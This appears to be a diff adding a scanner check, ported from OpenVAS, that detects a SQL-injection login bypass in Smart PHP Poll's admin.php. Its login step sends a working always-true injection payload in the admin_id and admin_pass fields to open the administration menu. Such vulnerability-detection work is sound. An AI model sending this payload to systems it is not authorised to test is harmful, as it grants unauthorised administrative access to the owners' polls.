@@ -1,0 +1,107 @@
+# Smart PHP Poll — administration login bypass through SQL injection in the login form
+#
+# admin.php builds its login query from admin_id and admin_pass without escaping, so the classic
+# "admin 'or'1'='1" value in both fields is accepted and the administration menu is served.
+#
+# Detection (QoD 75), once per candidate directory:
+#   1. GET <dir>/admin.php must hold the Smart PHP Poll "Administration Panel" heading (product fingerprint).
+#   2. Baseline: that unauthenticated page must NOT already show the menu (Main Menu + Logout), so a server
+#      that serves the menu to everyone is discarded.
+#   3. POST the injected login; the reply must now show Main Menu, Logout and the Smart PHP Poll heading.
+# The login only opens an administration session; nothing is changed on the device.
+#
+# Ported from OpenVAS/Greenbone NVT 2015/gb_smart_php_poll_auth_bypass_vuln.nasl (GPL-2.0-only).
+# Improvement over the NASL: baseline request before the login.
+uid: 6b35b4c5-be38-41d9-baf6-c7cc197cbaa9
+name: "Smart PHP Poll administration login bypass"
+description: |
+  The administration login of Smart PHP Poll accepts an injected value in its admin_id and admin_pass
+  fields and opens the administration menu without valid credentials.
+
+  This check requests admin.php in the usual installation directories, recognises the Smart PHP Poll
+  "Administration Panel" page and confirms that the menu is not shown before logging in, then submits the
+  login form with an always-true SQL condition in both fields. The issue is reported when the answer shows
+  the administration menu (Main Menu and Logout links). Only the login is performed; no poll data is changed.
+cves: []
+severity: critical
+category: auth-bypass
+confidence_base: 0.30
+tags: [smart-php-poll, poll, php, sqli, login-bypass]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2015/gb_smart_php_poll_auth_bypass_vuln.nasl (GPL-2.0-only)
+  - "https://www.exploit-db.com/search?q=smart+php+poll"
+
+steps:
+  # Loop group: every following step runs once per candidate directory.
+  - id: init-admin
+    action: set_var
+    var_name: admin_r
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["", "/smart_php_poll", "/poll"]
+
+  - id: init-post
+    action: set_var
+    var_name: post_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-is-spp
+    action: set_var
+    var_name: is_spp
+    var_value: false
+
+  - id: admin-page
+    action: http_request
+    method: GET
+    path: "{{dir}}/admin.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    store_as: admin_r
+
+  - id: fingerprint
+    action: match
+    source: admin_r.body
+    pattern: ">Smart PHP Poll[^\\n]*Administration Panel<"
+    on_match:
+      set_vars:
+        is_spp: true
+
+  - id: login
+    action: http_request
+    method: POST
+    path: "{{dir}}/admin.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    headers:
+      Content-Type: application/x-www-form-urlencoded
+    body: "admin_id=admin+%27or%27+1%3D1&admin_pass=admin+%27or%27+1%3D1"
+    condition: "is_spp"
+    store_as: post_r
+
+  - id: check
+    action: script
+    code: |
+      let menu = |b| stridx(b, ">Main Menu<") >= 0 && stridx(b, ">Logout<") >= 0;
+      #{ ok: is_spp && post_r.status >= 200 && post_r.status < 400 && !menu.call(admin_r.body) && menu.call(post_r.body) && stridx(post_r.body, ">Smart PHP Poll") >= 0 }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Smart PHP Poll administration login bypass"
+        description: "The Smart PHP Poll administration login accepted an always-true SQL condition in admin_id and admin_pass and served the administration menu, which was not shown before the login: anyone who can reach admin.php can administer the polls."
+        remediation: "Upgrade Smart PHP Poll to a release that escapes the login fields, or remove it, and restrict access to admin.php."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "POST {{dir}}/admin.php with an injected admin_id / admin_pass returned the administration menu (Main Menu, Logout), which the unauthenticated page did not show"
+      stop: true
